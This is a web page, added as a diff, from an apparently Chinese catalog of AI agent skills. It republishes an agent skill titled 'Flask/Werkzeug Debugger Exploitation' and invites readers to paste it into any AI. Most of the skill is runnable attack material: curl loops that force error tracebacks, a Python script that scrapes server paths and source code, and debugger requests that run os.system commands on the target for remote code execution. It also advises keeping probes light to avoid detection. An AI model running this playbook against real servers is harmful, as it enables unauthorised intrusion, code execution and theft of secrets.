@@ -1,0 +1,119 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Exploit Flask/Werkzeug debugger exposure for traceback and SECRET leaks.">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>Flask/Werkzeug Debugger Exploitation · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>Flask/Werkzeug Debugger Exploitation</h1>
+<p class="lede">Exploit Flask/Werkzeug debugger exposure for traceback and SECRET leaks.</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-flask-werkzeug-attack-b6b2044045/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-flask-werkzeug-attack-b6b2044045-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/flask-werkzeug-attack/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/flask-werkzeug-attack/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><p>Flask applications with <code>debug=True</code> enable the Werkzeug debugger, which exposes stack traces and (optionally) an interactive Python console. The debugger runs at the same port as the Flask app and activates on any unhandled exception (HTTP 500).</p><h4>When to Use</h4><ul><li>Port scan reveals an unknown HTTP service on a non-standard port (8080, 8081, 8084, 5000, 8000, etc.)</li><li>An API endpoint returns HTTP 500 with a Flask/Werkzeug error page</li><li>A <code>?__debugger__=yes</code> parameter appears in URL resources (CSS, JS, PNG)</li><li>The error page contains <code>var CONSOLE_MODE</code>, <code>var EVALEX</code>, or <code>SECRET=</code> in the HTML</li></ul><h4>Prerequisites</h4><ul><li><code>terminal</code> with curl</li><li>A Flask API server with <code>debug=True</code> in production (misconfiguration)</li><li>An endpoint that triggers HTTP 500 (unhandled exception)</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Check if Werkzeug debugger is active — trigger an error
+export TARGET=target.com
+export PORT=5000   # set to the observed Werkzeug port
+
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://${TARGET}:${PORT}/sitemap.xml&quot; 2&gt;/dev/null | grep -oE &quot;(Werkzeug|Debugger|SECRET|CONSOLE_MODE|EVALEX)&quot; | head -5
+
+# Try to trigger error on common paths
+for path in &quot;/error&quot; &quot;/500&quot; &quot;/test&quot; &quot;/debug&quot; &quot;/sitemap.xml&quot; &quot;/env&quot; &quot;/config&quot;; do
+  result=$(curl --max-time 30 --connect-timeout 10 -sk &quot;https://${TARGET}:${PORT}$path&quot; 2&gt;/dev/null)
+  if echo &quot;$result&quot; | grep -q &quot;Traceback\|Error\|Werkzeug&quot;; then
+    echo &quot;TRIGGERED: $path&quot;
+    echo &quot;$result&quot; | grep -oE &#x27;(File|Error|SECRET|CONSOLE_MODE|EVALEX)[^&lt;]*&#x27; | head -5
+  fi
+done</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Quick Detection</h4><pre><code class="language-bash"># Check if Werkzeug debugger is active — trigger an error
+export TARGET=target.com
+export PORT=5000   # set to the observed Werkzeug port
+
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://${TARGET}:${PORT}/sitemap.xml&quot; 2&gt;/dev/null | grep -oE &quot;(Werkzeug|Debugger|SECRET|CONSOLE_MODE|EVALEX)&quot; | head -5
+
+# Try to trigger error on common paths
+for path in &quot;/error&quot; &quot;/500&quot; &quot;/test&quot; &quot;/debug&quot; &quot;/sitemap.xml&quot; &quot;/env&quot; &quot;/config&quot;; do
+  result=$(curl --max-time 30 --connect-timeout 10 -sk &quot;https://${TARGET}:${PORT}$path&quot; 2&gt;/dev/null)
+  if echo &quot;$result&quot; | grep -q &quot;Traceback\|Error\|Werkzeug&quot;; then
+    echo &quot;TRIGGERED: $path&quot;
+    echo &quot;$result&quot; | grep -oE &#x27;(File|Error|SECRET|CONSOLE_MODE|EVALEX)[^&lt;]*&#x27; | head -5
+  fi
+done</code></pre><h4>Phase 1 — Information Disclosure</h4><p>The Werkzeug debugger exposes:</p><h5>1a — Server Paths (from Traceback)</h5><pre><code>File &quot;/var/www/html/target-app-backend/venv/lib/python3.10/site-packages/flask/app.py&quot;
+File &quot;/var/www/html/target-app-backend/venv/lib/python3.10/site-packages/flask_cors/extension.py&quot;
+File &quot;/var/www/html/target-app-backend/venv/lib/python3.10/site-packages/...&quot;</code></pre><h5>1b — Debugger SECRET (from HTML)</h5><pre><code class="language-html">&lt;script&gt;
+  var CONSOLE_MODE = false,
+      EVALEX = false,
+      EVALEX_TRUSTED = false,
+      SECRET=&quot;vYQ93K...8cww&quot;;
+&lt;/script&gt;</code></pre><h5>1c — Framework &amp; Language Version</h5><ul><li>Flask framework (Python 3.x)</li><li>flask_cors extension status</li><li>Full call stack with line numbers</li><li>Source code context (5 lines around each frame)</li></ul><h5>1d — Full Code Context Extraction</h5><pre><code class="language-python">import os, requests, re
+
+HOST = os.environ.get(&quot;TARGET&quot;, &quot;target.com&quot;)
+PORT = os.environ.get(&quot;PORT&quot;, &quot;5000&quot;)
+resp = requests.get(f&quot;https://{HOST}:{PORT}/ERROR_PATH&quot;, verify=False)
+traceback = resp.text
+
+# Extract all filenames from traceback frames
+files = re.findall(r&#x27;File\s+\&quot;([^\&quot;]+)\&quot;&#x27;, traceback)
+for f in files:
+    print(f&quot;  {f}&quot;)
+
+# Extract source code snippets
+sources = re.findall(r&#x27;&lt;pre[^&gt;]*class=&quot;source[^&quot;]*&quot;[^&gt;]*&gt;(.*?)&lt;/pre&gt;&#x27;, traceback, re.DOTALL)
+for s in sources:
+    clean = re.sub(r&#x27;&lt;[^&gt;]+&gt;&#x27;, &#x27;&#x27;, s)
+    print(clean[:200])</code></pre><h4>Phase 2 — Debugger Console Access (RCE)</h4><p>The Werkzeug debugger console allows Python code execution on the server IF <code>EVALEX=true</code> and <code>CONSOLE_MODE=true</code>.</p><h5>2a — Check Console Status</h5><pre><code class="language-bash"># The SECRET and console mode are in the HTML
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://${TARGET}:${PORT}/sitemap.xml&quot; | grep -oE &#x27;(CONSOLE_MODE|EVALEX|EVALEX_TRUSTED|SECRET)=&quot;?[^&quot;&amp;;]+&#x27;</code></pre><h5>2b — Console Access (if enabled)</h5><p>If <code>EVALEX=true</code>:</p><pre><code class="language-bash"># Access the console
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://${TARGET}:${PORT}/console&quot;</code></pre><p><strong>Signal check:</strong> If <code>/console</code> returns HTTP 400 (not 404), the debugger IS active but the console is disabled. HTTP 404 means no debugger at all. HTTP 200 with console UI means RCE is available.</p><p>If <code>EVALEX=true</code>:</p><pre><code class="language-bash"># Execute Python commands (POST to the debugger endpoint)
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://${TARGET}:${PORT}/sitemap.xml?__debugger__=yes&amp;cmd=e&amp;s=SECRET&quot; \
+  -d &quot;code=__import__(&#x27;os&#x27;).system(&#x27;id&#x27;)&quot;
+
+# Alternative: GET-based eval
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://${TARGET}:${PORT}/sitemap.xml?__debugger__=yes&amp;cmd=eval&amp;code=__import__(&#x27;os&#x27;).system(&#x27;id&#x27;)&amp;s=SECRET&quot;</code></pre><p><strong>Note:</strong> The console endpoint may require specific method (POST vs GET) and may return HTTP 405 if the wrong method is used. Test both.</p><h5>2c — Working with a Disabled Console</h5><p>If <code>EVALEX=false</code> (most common in production), the console is <strong>disabled</strong> and cannot execute commands. However:</p><ol><li><strong>SECRET is still valuable</strong> — it confirms dynamic debugger is active</li><li><strong>Traceback still leaks</strong> — full server paths, framework versions, source code context</li><li><strong>Look for <code>?__debugger__=yes</code></strong> — this is the debugger interface itself; if it loads, the debugger is partially active</li><li><strong>Check for source code in error pages</strong> — some endpoints may return full source context without needing the console</li></ol><h4>Phase 3 — Directory/Path Probing</h4><p>Beyond the specific error-triggering path, probe for other endpoints that may leak different info:</p><pre><code class="language-bash"># Path traversal in error generation
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://${TARGET}:${PORT}/path/to/../sitemap.xml&quot;
+
+# Test various HTTP methods
+curl --max-time 30 --connect-timeout 10 -sk -X OPTIONS &quot;https://${TARGET}:${PORT}/sitemap.xml&quot;
+curl --max-time 30 --connect-timeout 10 -sk -X PUT &quot;https://${TARGET}:${PORT}/sitemap.xml&quot;
+curl --max-time 30 --connect-timeout 10 -sk -X DELETE &quot;https://${TARGET}:${PORT}/sitemap.xml&quot;
+
+# Check if error page returns CORS headers
+curl --max-time 30 --connect-timeout 10 -sk -D- &quot;https://${TARGET}:${PORT}/sitemap.xml&quot; | grep -i access-control</code></pre><h4>Pitfalls</h4><ul><li><strong>EVALEX=false means NO RCE through the console.</strong> Do not waste time trying to execute code when console mode is disabled.</li><li><strong>The SECRET is not enough.</strong> Even with the correct SECRET, the console must be enabled for code execution.</li><li><strong>Not all HTTP 500 pages are Werkzeug.</strong> Plain Flask error pages without HTML formatting or with JSON-only responses are NOT the Werkzeug debugger. The debugger has a distinctive blue-themed HTML page with collapsible traceback frames and source code context.</li><li><strong>The debugger may be behind CORS.</strong> Check <code>Access-Control-Allow-Origin</code> headers — CORS wildcard on the debugger page means an attacker-controlled website can read the SECRET and traceback via fetch().</li><li><strong>Triggering errors leaves logs.</strong> Every debugger page request generates a 500 error in the server logs. Be conservative to avoid detection.</li></ul><h4>Verification</h4><ul><li>A finding requires the Werkzeug traceback HTML (collapsible frames, debugger assets), not any HTTP 500.</li><li><code>/console</code> returning 400 proves the debugger is active but the console is disabled; only a console POST that returns command output proves RCE.</li><li>The full traceback frames and any leaked <code>SECRET</code> are recorded beneath <code>${OUTPUT_DIR:-./output}</code>.</li></ul><hr><h4>Related Skills</h4><ul><li><strong><code>hunt-rce</code></strong> — General RCE hunting; console-enabled Werkzeug would be RCE</li><li><strong><code>hunt-frameworks</code></strong> — Python-framework vulnerability hunting (Django, FastAPI)</li><li><strong><code>js-secrets-extraction</code></strong> — Finding API keys that may work with the Flask API</li><li><strong><code>source-leak-hunt</code></strong> — Finding .env and config files that may contain Flask SECRET_KEY</li><li><strong><code>hunt-cache-poison</code></strong> — Cache poisoning via Werkzeug error page (if CDN caches the 500 response)</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/flask-werkzeug-attack">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>flask-werkzeug-attack</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 447b3f6ad58caa8d347be6ad76722077fbd1f7b7a2d9d73b5759410475b921e4</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
